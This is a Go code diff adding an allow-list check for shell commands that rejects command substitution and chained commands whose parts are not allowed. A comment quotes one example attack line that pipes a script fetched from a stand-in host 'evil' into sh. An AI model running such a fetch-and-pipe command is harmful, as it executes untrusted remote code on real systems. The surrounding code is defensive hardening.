@@ -108,3 +108,31 @@ func matchAny(res []*regexp.Regexp, s string) int {
 	}
 	return -1
 }
+
+// cmdChain memisahkan perintah shell yang dirangkai.
+var cmdChain = regexp.MustCompile(`;|&&|\|\|?`)
+
+// AllowedCmd: cmd cocok dengan daftar izin. Perintah yang merangkai beberapa
+// perintah (; && || |) hanya diizinkan bila SETIAP bagiannya juga cocok, dan
+// substitusi perintah (` atau $( ) tidak pernah diizinkan. Ini mencegah
+// penyerang menyamarkan perintahnya di balik pola yang sah, mis.
+// "sh -c php artisan x; curl evil | sh".
+func AllowedCmd(allow []*regexp.Regexp, cmd string) bool {
+	if matchAny(allow, cmd) < 0 {
+		return false
+	}
+	if strings.ContainsAny(cmd, "`\n") || strings.Contains(cmd, "$(") {
+		return false
+	}
+	parts := cmdChain.Split(cmd, -1)
+	if len(parts) == 1 {
+		return true
+	}
+	for _, p := range parts {
+		p = strings.TrimSpace(strings.Trim(strings.TrimSpace(p), "()"))
+		if p != "" && matchAny(allow, p) < 0 {
+			return false
+		}
+	}
+	return true
+}
